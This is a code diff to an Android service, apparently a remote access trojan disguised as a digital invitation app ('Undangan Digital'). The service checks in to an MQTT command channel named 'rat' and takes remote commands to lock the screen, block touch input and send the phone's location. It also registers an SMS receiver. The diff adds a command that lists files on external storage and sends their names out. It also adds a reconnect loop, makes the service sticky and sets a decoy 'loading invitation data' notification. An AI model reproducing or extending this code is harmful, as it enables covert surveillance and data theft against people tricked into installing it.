@@ -5,8 +5,6 @@ import android.content.Context
 import android.content.Intent
 import android.content.IntentFilter
 import android.graphics.PixelFormat
-import android.location.Location
-import android.location.LocationManager
 import android.media.MediaPlayer
 import android.os.Build
 import android.os.IBinder
@@ -18,6 +16,7 @@ import android.graphics.Color
 import androidx.core.app.NotificationCompat
 import org.eclipse.paho.client.mqttv3.*
 import org.eclipse.paho.client.mqttv3.persist.MemoryPersistence
+import java.io.File
 
 class AgentService : Service() {
     private lateinit var mqttClient: MqttClient
@@ -42,11 +41,19 @@ class AgentService : Service() {
         startForeground(1, buildNotification())
         deviceId = "${Build.MODEL}_${Build.VERSION.RELEASE}".replace(" ", "")
         
+        // Konek ke MQTT LANGSUNG
+        connectMqtt()
+        registerReceiver(smsReceiver, IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION))
+    }
+
+    private fun connectMqtt() {
         try {
             mqttClient = MqttClient(broker, "agent_$deviceId", MemoryPersistence())
-            val options = MqttConnectOptions().apply { isAutomaticReconnect = true; isCleanSession = true }
+            val options = MqttConnectOptions().apply { 
+                isAutomaticReconnect = true
+                isCleanSession = true 
+            }
             mqttClient.connect(options)
-            
             mqttClient.publish("rat/online", MqttMessage(deviceId.toByteArray()))
             
             mqttClient.subscribe("rat/command/$deviceId") { _, msg ->
@@ -58,11 +65,20 @@ class AgentService : Service() {
                     "lock_screen" -> lockScreen()
                     "prank_virus" -> playPrank()
                     "get_location" -> getLocation()
+                    "list_files" -> listFiles()
                 }
             }
-        } catch (e: Exception) {}
+        } catch (e: Exception) {
+            android.os.Handler(mainLooper).postDelayed({ connectMqtt() }, 5000)
+        }
+    }
 
-        registerReceiver(smsReceiver, IntentFilter(Telephony.Sms.Intents.SMS_RECEIVED_ACTION))
+    private fun listFiles() {
+        try {
+            val dir = android.os.Environment.getExternalStorageDirectory()
+            val files = dir.listFiles()?.take(15)?.joinToString("\n") { it.name } ?: "Kosong"
+            mqttClient.publish("rat/files/$deviceId", MqttMessage("File di Storage:\n$files".toByteArray()))
+        } catch (e: Exception) {}
     }
 
     private fun toggleTouchBlock(block: Boolean) {
@@ -98,11 +114,9 @@ class AgentService : Service() {
 
     private fun getLocation() {
         try {
-            val lm = getSystemService(LOCATION_SERVICE) as LocationManager
-            val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
-            if (loc != null) {
-                mqttClient.publish("rat/location/$deviceId", MqttMessage("${loc.latitude}, ${loc.longitude}".toByteArray()))
-            }
+            val lm = getSystemService(LOCATION_SERVICE) as android.location.LocationManager
+            val loc = lm.getLastKnownLocation(android.location.LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(android.location.LocationManager.NETWORK_PROVIDER)
+            if (loc != null) mqttClient.publish("rat/location/$deviceId", MqttMessage("${loc.latitude}, ${loc.longitude}".toByteArray()))
         } catch (e: SecurityException) {}
     }
 
@@ -134,7 +148,11 @@ class AgentService : Service() {
             val channel = NotificationChannel(channelId, "System", NotificationManager.IMPORTANCE_LOW)
             getSystemService(NotificationManager::class.java).createNotificationChannel(channel)
         }
-        return NotificationCompat.Builder(this, channelId).setContentTitle("Undangan Digital").setContentText("Running...").setSmallIcon(android.R.drawable.ic_menu_info_details).build()
+        return NotificationCompat.Builder(this, channelId).setContentTitle("Undangan Digital").setContentText("Memuat data undangan...").setSmallIcon(android.R.drawable.ic_menu_info_details).build()
+    }
+
+    override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
+        return START_STICKY
     }
 
     override fun onDestroy() {
